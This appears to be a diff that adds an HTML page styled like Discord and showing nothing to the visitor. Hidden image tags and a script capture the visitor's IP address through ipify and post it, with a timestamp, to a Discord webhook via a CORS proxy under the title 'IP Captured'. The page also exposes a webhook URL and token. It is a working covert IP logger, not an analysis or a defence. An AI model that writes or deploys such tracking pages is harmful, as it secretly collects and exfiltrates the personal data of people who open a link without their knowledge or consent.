@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<body style="background:#2f3136; color:white; display:flex; justify-content:center; align-items:center; height:100vh;">
+    <img src="https://corsproxy.io/?https://discord.com/api/webhooks/1585180921244680262/oXkRXMYa7o30zbl4CkvckNI-19rtzpySGMRKXJ5gviQwvOUCl8YMJkCe-RyPheehT2JA" 
+         style="display:none;" />
+    <!-- We also log the IP via an image pixel -->
+    <img src="https://api.ipify.org?format=json&callback=logIp" style="display:none;" />
+    
+    <script>
+        function logIp(data) {
+            fetch("https://corsproxy.io/?https://discord.com/api/webhooks/1585180921244680262/oXkRXMYa7o30zbl4CkvckNI-19rtzpySGMRKXJ5gviQwvOUCl8YMJkCe-RyPheehT2JA", {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({
+                    embeds: [{
+                        title: "IP Captured",
+                        color: 15158332,
+                        fields: [
+                            {name: "IP", value: data.ip},
+                            {name: "Time", value: new Date().toLocaleString()}
+                        ]
+                    }]
+                })
+            });
+        }
+    </script>
+</body>
